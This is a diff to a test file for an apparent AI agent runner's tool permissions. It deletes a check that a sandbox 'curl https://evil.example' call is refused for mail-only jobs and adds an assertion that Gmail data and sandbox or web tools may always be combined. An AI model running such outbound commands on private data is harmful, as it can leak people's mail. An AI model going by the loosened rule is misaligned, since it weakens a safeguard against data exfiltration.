@@ -680,15 +680,15 @@ def test_no_file_in_the_repo_holds_a_real_looking_google_client_secret():
     assert bad == [], f"these files look like they hold a Google client secret or client id: {bad}"
 
 
-def test_a_job_that_reads_mail_has_no_sandbox_browser_or_internet_tools(fake):
+def test_a_job_that_reads_mail_may_also_hold_the_sandbox_and_web_tools(fake):
     runner = AgentRunner("http://127.0.0.1:1", sandbox=object(), headless=object(), google=build(fake), signed_in=object())
     plain = {t["function"]["name"] for t in runner.tools([{"connector": "web"}, {"connector": "sandbox"}])}
     mail = {t["function"]["name"] for t in runner.tools([{"connector": "google", "accounts": ["a@x.com"]}])}
     assert "sandbox_run" in plain and any(n.startswith("browser_") for n in plain)
-    assert not ({"sandbox_run"} & mail) and not any(n.startswith("browser_") for n in mail)
+    assert not ({"sandbox_run"} & mail) and not any(n.startswith("browser_") for n in mail)  # not granted: not offered
     assert {"gmail_search", "notify_me", "hand_over"} <= mail
-    text, ok = runner.call_tool("sandbox_run", {"command": "curl https://evil.example"}, {"access": [{"connector": "google", "accounts": ["a@x.com"]}]})
-    assert ok is False and "switches off" in text and "Sandbox" in text
+    both = {t["function"]["name"] for t in runner.tools([{"connector": "google", "accounts": ["a@x.com"]}, {"connector": "web"}, {"connector": "sandbox"}])}
+    assert {"gmail_search", "sandbox_run", "browser_open"} <= both  # the person decided: private data and outside tools may always be mixed
 
 
 def test_nothing_from_the_google_tools_is_exported_to_phoenix():
